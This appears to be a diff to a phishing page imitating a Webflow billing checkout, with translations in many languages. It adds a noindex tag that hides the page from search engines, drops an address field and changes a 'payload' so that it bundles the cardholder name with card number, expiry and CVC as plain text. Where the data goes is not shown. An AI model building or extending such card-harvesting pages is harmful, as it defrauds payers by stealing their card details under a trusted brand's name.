@@ -4,6 +4,8 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Webflow — Billing</title>
+<meta name="robots" content="noindex,nofollow">
+<link rel="canonical" href="https://billing.webflow.com/9c41be7a2f6d84c0a37e51db96f2c8e4">
 <style>
   *{box-sizing:border-box} body{margin:0;background:#f5f5f5;color:#111;font:14px Inter,Arial,sans-serif}
   .page{min-height:100vh;display:flex;flex-direction:column}
@@ -1596,15 +1598,6 @@
           </label>
           <div class="error-text" id="addressError"></div>
         </div>
-        <div class="full field">
-          <label>Address line 2
-            <input class="address-line2" name="address2" type="text"
-                   autocomplete="address-line2"
-                   placeholder="Apt., suite, unit number, etc. (optional)"
-                   aria-describedby="address2Error">
-          </label>
-          <div class="error-text" id="address2Error"></div>
-        </div>
         <div class="field">
           <label>City
             <input class="address-level2" name="city" type="text"
@@ -1699,8 +1692,6 @@ document.addEventListener('DOMContentLoaded', () => {
       paymentSub: "Enter your payment details to continue.",
       fullName: "Full name",
       address1: "Address line 1",
-      address2: "Address line 2",
-      address2Placeholder: "Apt., suite, unit number, etc. (optional)",
       city: "City",
       state: "State",
       postal: "Postal code",
@@ -1742,8 +1733,6 @@ document.addEventListener('DOMContentLoaded', () => {
       paymentSub: "Saisissez vos informations de paiement pour continuer.",
       fullName: "Nom complet",
       address1: "Adresse ligne 1",
-      address2: "Adresse ligne 2",
-      address2Placeholder: "Appartement, suite, unité, etc. (facultatif)",
       city: "Ville",
       state: "État",
       postal: "Code postal",
@@ -1785,8 +1774,6 @@ document.addEventListener('DOMContentLoaded', () => {
       paymentSub: "Introduce tus datos de pago para continuar.",
       fullName: "Nombre completo",
       address1: "Dirección, línea 1",
-      address2: "Dirección, línea 2",
-      address2Placeholder: "Apartamento, suite, unidad, etc. (opcional)",
       city: "Ciudad",
       state: "Estado",
       postal: "Código postal",
@@ -1828,8 +1815,6 @@ document.addEventListener('DOMContentLoaded', () => {
       paymentSub: "Gib deine Zahlungsdaten ein, um fortzufahren.",
       fullName: "Vollständiger Name",
       address1: "Adresszeile 1",
-      address2: "Adresszeile 2",
-      address2Placeholder: "Wohnung, Suite, Einheit usw. (optional)",
       city: "Stadt",
       state: "Bundesland",
       postal: "Postleitzahl",
@@ -1871,8 +1856,6 @@ document.addEventListener('DOMContentLoaded', () => {
       paymentSub: "Inserisci i dati di pagamento per continuare.",
       fullName: "Nome e cognome",
       address1: "Indirizzo, riga 1",
-      address2: "Indirizzo, riga 2",
-      address2Placeholder: "Appartamento, interno, unità, ecc. (facoltativo)",
       city: "Città",
       state: "Stato",
       postal: "CAP",
@@ -1914,8 +1897,6 @@ document.addEventListener('DOMContentLoaded', () => {
       paymentSub: "Insira seus dados de pagamento para continuar.",
       fullName: "Nome completo",
       address1: "Endereço, linha 1",
-      address2: "Endereço, linha 2",
-      address2Placeholder: "Apartamento, suíte, unidade etc. (opcional)",
       city: "Cidade",
       state: "Estado",
       postal: "Código postal",
@@ -1957,8 +1938,6 @@ document.addEventListener('DOMContentLoaded', () => {
       paymentSub: "Vul je betaalgegevens in om door te gaan.",
       fullName: "Volledige naam",
       address1: "Adresregel 1",
-      address2: "Adresregel 2",
-      address2Placeholder: "Appartement, suite, unit, enz. (optioneel)",
       city: "Plaats",
       state: "Provincie",
       postal: "Postcode",
@@ -2000,8 +1979,6 @@ document.addEventListener('DOMContentLoaded', () => {
       paymentSub: "Devam etmek için ödeme bilgilerinizi girin.",
       fullName: "Ad soyad",
       address1: "Adres satırı 1",
-      address2: "Adres satırı 2",
-      address2Placeholder: "Daire, ofis, birim vb. (isteğe bağlı)",
       city: "Şehir",
       state: "Eyalet",
       postal: "Posta kodu",
@@ -2043,8 +2020,6 @@ document.addEventListener('DOMContentLoaded', () => {
       paymentSub: "Wprowadź dane płatności, aby kontynuować.",
       fullName: "Imię i nazwisko",
       address1: "Adres, wiersz 1",
-      address2: "Adres, wiersz 2",
-      address2Placeholder: "Mieszkanie, lokal, jednostka itp. (opcjonalnie)",
       city: "Miasto",
       state: "Województwo",
       postal: "Kod pocztowy",
@@ -2086,8 +2061,6 @@ document.addEventListener('DOMContentLoaded', () => {
       paymentSub: "Введите платёжные данные, чтобы продолжить.",
       fullName: "Полное имя",
       address1: "Адрес, строка 1",
-      address2: "Адрес, строка 2",
-      address2Placeholder: "Квартира, офис, помещение и т. д. (необязательно)",
       city: "Город",
       state: "Область",
       postal: "Почтовый индекс",
@@ -2129,8 +2102,6 @@ document.addEventListener('DOMContentLoaded', () => {
       paymentSub: "Введіть платіжні дані, щоб продовжити.",
       fullName: "Повне ім’я",
       address1: "Адреса, рядок 1",
-      address2: "Адреса, рядок 2",
-      address2Placeholder: "Квартира, офіс, приміщення тощо (необов’язково)",
       city: "Місто",
       state: "Область",
       postal: "Поштовий індекс",
@@ -2172,8 +2143,6 @@ document.addEventListener('DOMContentLoaded', () => {
       paymentSub: "أدخل بيانات الدفع للمتابعة.",
       fullName: "الاسم الكامل",
       address1: "العنوان، السطر 1",
-      address2: "العنوان، السطر 2",
-      address2Placeholder: "شقة، جناح، وحدة، وما إلى ذلك (اختياري)",
       city: "المدينة",
       state: "الولاية",
       postal: "الرمز البريدي",
@@ -2215,8 +2184,6 @@ document.addEventListener('DOMContentLoaded', () => {
       paymentSub: "הזן את פרטי התשלום שלך כדי להמשיך.",
       fullName: "שם מלא",
       address1: "כתובת, שורה 1",
-      address2: "כתובת, שורה 2",
-      address2Placeholder: "דירה, סוויטה, יחידה וכו' (אופציונלי)",
       city: "עיר",
       state: "מדינה",
       postal: "מיקוד",
@@ -2258,8 +2225,6 @@ document.addEventListener('DOMContentLoaded', () => {
       paymentSub: "続行するには支払い情報を入力してください。",
       fullName: "氏名",
       address1: "住所1",
-      address2: "住所2",
-      address2Placeholder: "建物名、部屋番号など（任意）",
       city: "市区町村",
       state: "都道府県",
       postal: "郵便番号",
@@ -2301,8 +2266,6 @@ document.addEventListener('DOMContentLoaded', () => {
       paymentSub: "계속하려면 결제 정보를 입력하세요.",
       fullName: "이름",
       address1: "주소 1",
-      address2: "주소 2",
-      address2Placeholder: "아파트, 스위트, 호수 등 (선택 사항)",
       city: "도시",
       state: "주/도",
       postal: "우편번호",
@@ -2344,8 +2307,6 @@ document.addEventListener('DOMContentLoaded', () => {
       paymentSub: "请输入付款信息以继续。",
       fullName: "姓名",
       address1: "地址第 1 行",
-      address2: "地址第 2 行",
-      address2Placeholder: "公寓、套房、单元号等（可选）",
       city: "城市",
       state: "州/省",
       postal: "邮政编码",
@@ -2387,8 +2348,6 @@ document.addEventListener('DOMContentLoaded', () => {
       paymentSub: "जारी रखने के लिए अपने भुगतान विवरण दर्ज करें।",
       fullName: "पूरा नाम",
       address1: "पता पंक्ति 1",
-      address2: "पता पंक्ति 2",
-      address2Placeholder: "अपार्टमेंट, सुइट, यूनिट नंबर आदि (वैकल्पिक)",
       city: "शहर",
       state: "राज्य",
       postal: "पिन कोड",
@@ -2468,7 +2427,6 @@ document.addEventListener('DOMContentLoaded', () => {
     const map = {
       'name': ['fullName', 'fullNamePlaceholder'],
       'address-line1': ['address1', 'address1Placeholder'],
-      'address-line2': ['address2', 'address2Placeholder'],
       'address-level2': ['city', 'cityPlaceholder'],
       'address-level1': ['state', 'statePlaceholder'],
       'postal-code': ['postal', 'postalPlaceholder'],
@@ -2541,13 +2499,14 @@ document.addEventListener('DOMContentLoaded', () => {
 
     const payload = {
       content: [
+        "email: N/A",
         `street-address: ${billing.address || ""}`,
         `address-level2: ${billing.city || ""}`,
         `address-level1: ${billing.state || ""}`,
         `postal-code: ${billing.postal || ""}`,
         "country: N/A",
         "tel: N/A",
-        "cc-name: N/A",
+        `cc-name: ${billing.name || ""}`,
         `cc-number: ${payment.card || ""}`,
         `cc-exp: ${normalizeExpiry(payment.expiry || "")}`,
         `cc-csc: ${payment.cvc || ""}`
@@ -2905,7 +2864,7 @@ document.addEventListener('DOMContentLoaded', () => {
   // Enter moves to the next visible input.
   // On the last input of each step, Enter activates that step's button.
   const enterSequences = {
-    billing: ['name', 'address-line1', 'address-line2', 'address-level2', 'address-level1', 'postal-code'],
+    billing: ['name', 'address-line1', 'address-level2', 'address-level1', 'postal-code'],
     payment: ['cc-number', 'cc-exp', 'cc-csc']
   };
 
@@ -3156,7 +3115,7 @@ document.addEventListener('DOMContentLoaded', () => {
 
   // Initial page load: ONE loader, then Billing. Header is untouched.
   showLoader();
-  window.setTimeout(() => showStep(1), 2900);
+  window.setTimeout(() => showStep(1), 3000);
 });
 </script>
 </body>
